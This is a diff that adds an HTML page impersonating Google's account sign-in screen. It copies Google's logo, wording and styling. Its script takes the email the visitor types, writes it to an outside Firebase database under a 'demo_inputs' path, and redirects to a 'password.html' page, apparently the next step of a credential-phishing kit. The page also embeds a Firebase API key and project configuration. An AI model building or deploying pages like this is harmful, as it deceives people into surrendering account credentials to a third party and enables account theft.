@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Sign in – Google Accounts </title>
+
+<style>
+  body {
+    margin: 0;
+    font-family: "Google Sans", Roboto, Arial, sans-serif;
+    background: #f1f5f9;
+  }
+  .sbtitle {
+    margin-top: 10px;
+    color: #3c4043;
+  }
+  .container {
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    min-height: 100vh;
+    padding: 20px;
+  }
+
+  .card {
+    background: #fff;
+    width: 100%;
+    max-width: 780px;
+    border-radius: 30px;
+    padding: 40px;
+    display: flex;
+    box-sizing: border-box;
+    flex-wrap: wrap;
+    box-shadow: 0 4px 12px rgba(0,0,0,0.05);
+  }
+
+  .left, .right { flex: 1 1 300px; text-align: center; }
+
+  .logo { width: 70px; }
+  .title { margin-top: 20px; font-size: 2.5rem; font-weight: 500; color: #202124; }
+
+  .input-box {
+    width: 100%;
+    padding: 12px;
+    font-size: 1rem;
+    border: 1px solid #dadce0;
+    border-radius: 6px;
+    margin-top: 20px;
+  }
+
+  .next-btn {
+    margin-top: 30px;
+    background: #1a73e8;
+    color: white;
+    border: none;
+    padding: 12px 30px;
+    font-size: 1rem;
+    border-radius: 25px;
+    cursor: pointer;
+  }
+
+  .frgtmsg{
+    color: #1a73e8;
+    margin-top: 10px;
+  }
+
+  .ntcmptr{
+    margin-top: -5px;
+    color: #3c4043;
+    font-size: 0.8rem;
+  }
+
+  .lrnmsg{
+    color: #1a73e8;
+  }
+
+</style>
+</head>
+<body>
+
+<div class="container">
+  <div class="card">
+
+    <div class="left">
+      <img src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_272x92dp.png" class="logo">
+      <div class="title">Sign in</div>
+      <div class="sbtitle">with your Google Account. This account will be available to other Google apps in the browser.</div>
+    </div>
+
+    <div class="right">
+      <input type="text" id="testField1" class="input-box" placeholder="Email or Phone">
+
+      <div class="frgtmsg">Forgot email?</div> <br>
+      <div class="ntcmptr">Not your computer? Use Guest mode to sign in privately.<p class="lrnmsg">Learn More</p></div>
+
+      <button class="next-btn" onclick="goNext()">Next</button>
+    </div>
+
+  </div>
+</div>
+
+<script type="module">
+import { initializeApp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js";
+import { getDatabase, ref, set } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-database.js";
+
+const firebaseConfig = {
+  apiKey: "AIzaSyBwxf2veAYV1cAziiaXRdeGzwROf8zuESg",
+  authDomain: "saj-digital-lab.firebaseapp.com",
+  projectId: "saj-digital-lab",
+  storageBucket: "saj-digital-lab.firebasestorage.app",
+  messagingSenderId: "724516967238",
+  appId: "1:724516967238:web:c5b7a8f573fd3859ee8b47",
+  measurementId: "G-5D9WGVK5BL",
+  databaseURL: "https://saj-digital-lab-default-rtdb.asia-southeast1.firebasedatabase.app/"
+};
+
+const app = initializeApp(firebaseConfig);
+const db = getDatabase(app);
+
+function goNext() {
+  const v1 = document.getElementById("testField1").value.trim();
+  if(!v1){ alert("Please enter email"); return; }
+
+  localStorage.setItem("demo1", v1);
+
+  // create id and save it for next page
+  const id = Date.now();
+  localStorage.setItem("demo_id", id);
+
+  // save in firebase
+  set(ref(db, "demo_inputs/" + id), {
+    demo_text_1: v1,
+    timestamp: new Date().toISOString()
+  });
+
+  // redirect to password page
+  window.location.href = "password.html";
+}
+
+window.goNext = goNext;
+</script>
+
+</body>
+</html>
